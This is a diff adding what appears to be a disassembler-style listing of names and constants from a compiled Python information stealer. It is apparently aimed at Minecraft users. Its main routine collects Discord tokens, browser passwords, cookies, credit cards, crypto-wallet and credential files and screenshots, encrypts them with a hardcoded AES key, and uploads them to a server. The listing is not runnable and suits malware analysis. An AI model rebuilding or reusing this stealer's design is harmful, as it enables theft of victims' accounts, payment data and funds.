@@ -1,0 +1,443 @@
+MODULE app
+==========
+
+Names, texts and values used by each function, in machine code order.
+This is not source code. Branches and loops are not shown. Most logging calls are hidden.
+
+
+----------------------------------------------------------------------
+FUNCTION _debug_dump   (address 0x4eb0, 14234 bytes)
+Developer description: Dump all collected data to local directory for debugging.
+
+  'datetime'
+  'now'
+  ('%Y%m%d_%H%M%S')
+  'strftime'
+  'join'
+  '__file__'
+  'debug_dump'
+  '..'
+  'makedirs'
+  {'exist_ok': True}
+  'Debug dump started'
+  'dir='
+  'user_data'
+  'copy'
+  'get'
+  ('screenshot')
+  'screenshot'
+  slice(None, 100, None)
+  '... [TRUNCATED, '
+  ' chars total]'
+  'screenshot'
+  'join'
+  'user_data.json'
+  'utf-8'
+  'w'
+  'json'
+  'dump'
+  {'indent': 2, 'default': str}
+  'Dumped user_data'
+  'path='
+  'collected_files'
+  'join'
+  'files'
+  'collected_files'
+  'join'
+  'category'
+  'value'
+  'makedirs'
+  {'exist_ok': True}
+  'join'
+  'name'
+  'wb'
+  'write'
+  'data'
+  'Dumped file'
+  'name='
+  'name'
+  ' category='
+  'category'
+  'value'
+  'join'
+  'logs.json'
+  'utf-8'
+  'w'
+  'json'
+  'dump'
+  'get_logs'
+  {'indent': 2}
+  'Dumped logs'
+  'path='
+  'Debug dump complete'
+  'dir='
+
+----------------------------------------------------------------------
+FUNCTION _submit_logs   (address 0x8650, 6316 bytes)
+
+  'get_logs'
+  ('sl0', 'empty')
+  'No logs to submit'
+  'Log list is empty'
+  'config'
+  'USER_ID'
+  'log_uuid'
+  ('sl1', 'noid')
+  'Cannot submit logs'
+  'Missing userId and logUuid'
+  'sl2'
+  'n'
+  'Submitting logs'
+  'count='
+  'logs'
+  'userId'
+  'config'
+  'USER_ID'
+  'logUuid'
+  'log_uuid'
+  'http'
+  '/submitLogs'
+  'shard_post'
+  'ok'
+  ('sl3', 'ok')
+  'Logs submitted'
+  'Successfully sent logs to server'
+  'sl4'
+  'st'
+  'status_code'
+  'N'
+  'Log submission failed'
+  'resp='
+  'status_code'
+  'None'
+
+----------------------------------------------------------------------
+FUNCTION _submit_data   (address 0x9f00, 11527 bytes)
+
+  'Crypto.Cipher'
+  ('AES')
+  'AES'
+  'Crypto.Random'
+  ('get_random_bytes')
+  'get_random_bytes'
+  'sd0'
+  'k'
+  'user_data'
+  'Submitting data'
+  'keys='
+  'user_data'
+  'keys'
+  'json'
+  'dumps'
+  'user_data'
+  'encode'
+  ('utf-8')
+  'zlib'
+  'compress'
+  {'level': 1}
+  (12)
+  [47, 130, 193, 119, 125, 206, 79, 173, 120, 158, 49, 124, 220, 92, 167, 161, 249, 236, 69, 6, 124, 95, 138, 64, 228, 167, 38, 225, 163, 215, 148, 114]
+  range(0, 32, 1)
+  23
+  90
+  255
+  'new'
+  'MODE_GCM'
+  ('nonce')
+  'encrypt_and_digest'
+  'b64encode'
+  'decode'
+  ('ascii')
+  'http'
+  '/submitData'
+  'e'
+  'shard_post'
+  ('sd1', 'no.resp')
+  'Data submission failed'
+  'No response received'
+  'ok'
+  'sd2'
+  'st'
+  'status_code'
+  'Data submission failed'
+  'status='
+  'status_code'
+  'json'
+  'get'
+  ('logUuid', '')
+  'log_uuid'
+  'Data submitted'
+  'log_uuid'
+  'logUuid='
+  'log_uuid'
+  slice(None, 8, None)
+  '...'
+  'no logUuid'
+  'submission_succeeded'
+  'sd3'
+  'ok.'
+  'log_uuid'
+  slice(None, 6, None)
+  'noid'
+  'sd4'
+  slice(None, 30, None)
+  'Parse response failed'
+
+----------------------------------------------------------------------
+FUNCTION _submit_files   (address 0xcc10, 9946 bytes)
+
+  'log_uuid'
+  ('sf0', 'noid')
+  'Cannot submit files'
+  'No logUuid available'
+  'collected_files'
+  'sf1'
+  'n'
+  'Submitting files'
+  'count='
+  'collected_files'
+  'Uploading file '
+  '/'
+  'name='
+  'name'
+  'file'
+  'data'
+  'X-Tracking-ID'
+  'shard_post'
+  ('files', 'extra_headers')
+  ('/submitFile')
+  'ok'
+  'sf2'
+  '/'
+  '.ok'
+  'File uploaded '
+  '/'
+  'name='
+  'name'
+  'sf3'
+  '/'
+  '.fail'
+  'File upload failed '
+  '/'
+  'name='
+  'name'
+  'http'
+  'log_uuid'
+
+----------------------------------------------------------------------
+FUNCTION run   (address 0xf2f0, 32996 bytes)
+
+  'clear'
+  ('a0', 'init')
+  'time'
+  'Starting ManagementEngine'
+  'Initializing application'
+  'http'
+  'enable_doh'
+  ('a1', 'cfg')
+  'config'
+  'init'
+  'Forge'
+  'Fabric'
+  ['DoubleClick', 'Remote', 'EXE', 'DLL', 'Captcha', 'DiscordInjection', 'Powershell']
+  'config'
+  'ENV'
+  'Minecraft'
+  'config'
+  'ENV'
+  'CPyRuntime'
+  'Unknown'
+  'userId'
+  'config'
+  'USER_ID'
+  'executionEnvironment'
+  'config'
+  'ENV'
+  'executionEnvironmentType'
+  'user_data'
+  'config'
+  'PREFIRE_ID'
+  'config'
+  'PREFIRE_ID'
+  'user_data'
+  'prefireId'
+  'config'
+  'TAG'
+  'config'
+  'TAG'
+  'user_data'
+  'tag'
+  'config'
+  'MC_INFO'
+  'config'
+  'MC_INFO'
+  'user_data'
+  'minecraftInfo'
+  'time'
+  1000
+  'Config complete'
+  'env='
+  'config'
+  'ENV'
+  ' type='
+  ' took='
+  'ms'
+  'a2'
+  'cfg.ok.'
+  slice(None, 3, None)
+  'config'
+  'DEBUG_DUMP'
+  'API_HOST'
+  'USER_ID'
+  ('a2.1', 'stg.start')
+  'staging'
+  'stage_async'
+  'config'
+  'API_HOST'
+  'config'
+  'USER_ID'
+  ('a3', 'sys')
+  'system_info'
+  'get_system_info'
+  'user_data'
+  'systemInfo'
+  ('a4', 'scr')
+  'screenshot'
+  'take_screenshot'
+  'screenshot'
+  ('a5', 'dsc')
+  'discord'
+  'get_discord_tokens'
+  'discordTokens'
+  ('a6', 'brw.cr')
+  'browser'
+  'get_browser_data'
+  ('a7', 'brw.fx')
+  'firefox'
+  'get_firefox_passwords'
+  'firefox'
+  'get_firefox_cookies'
+  'firefox'
+  'get_firefox_autofills'
+  'passwords'
+  'cookies'
+  'creditCards'
+  'googleTokens'
+  'autofills'
+  'user_data'
+  'browserData'
+  'a8'
+  'brw.ok.p'
+  '.c'
+  ('a9', 'brw.fil')
+  'browser'
+  'get_browser_files'
+  'firefox'
+  'get_firefox_files'
+  'append'
+  'collected_files'
+  ('a10', 'mcr')
+  'minecraft'
+  'get_minecraft_files'
+  'append'
+  ('a11', 'wal')
+  'wallets'
+  'get_wallet_files'
+  'append'
+  ('a12', 'ext')
+  'browser_extensions'
+  'get_browser_extension_files'
+  'append'
+  ('a13', 'cred')
+  'credentials'
+  'get_credential_files'
+  'append'
+  ('a14', 'kw')
+  'collected_files'
+  'name'
+  'keywords'
+  'get_keyword_files'
+  'append'
+  'collected_files'
+  'a15'
+  'fil.ok.'
+  'collected_files'
+  'get_file_info'
+  'user_data'
+  'fileInfo'
+  'config'
+  'DEBUG_DUMP'
+  ('a16', 'dbg.dmp')
+  '_debug_dump'
+  'submission_succeeded'
+  ('a16', 'sub.dat')
+  '_submit_data'
+  ('a17', 'sub.fil')
+  '_submit_files'
+  'a.fatal'
+  slice(None, 50, None)
+  'Fatal error'
+  '__name__'
+  ': '
+  'config'
+  'DEBUG_DUMP'
+  'time'
+  1000
+  'Debug execution complete'
+  'total='
+  'ms'
+  'a99'
+  'dbg.fin.'
+  'submission_succeeded'
+  ('a18', 'retry')
+  'Retrying submission'
+  'Primary submission failed, attempting retry'
+  '_submit_data'
+  '_submit_files'
+  ('a19', 'logs')
+  '_submit_logs'
+  'is_alive'
+  ('a20', 'stg.wait')
+  'Waiting for staging'
+  'Staging still running, waiting...'
+  'join'
+  ('a21', 'stg.done')
+  'Staging complete'
+  'Staging thread finished'
+  'time'
+  1000
+  'Execution complete'
+  'total='
+  'ms logs='
+  'get_logs'
+  'config'
+  'DEBUG_DUMP'
+  'time'
+  1000
+  'Debug execution complete'
+  'total='
+  'ms'
+  'a99'
+  'dbg.fin.'
+  'submission_succeeded'
+  ('a18', 'retry')
+  'Retrying submission'
+  'Primary submission failed, attempting retry'
+  '_submit_data'
+  '_submit_files'
+  ('a19', 'logs')
+  '_submit_logs'
+  'is_alive'
+  ('a20', 'stg.wait')
+  'Waiting for staging'
+  'Staging still running, waiting...'
+  'join'
+  ('a21', 'stg.done')
+  'Staging complete'
+  'Staging thread finished'
+  'time'
+  1000
+  'Execution complete'
+  'total='
+  'ms logs='
+  'get_logs'
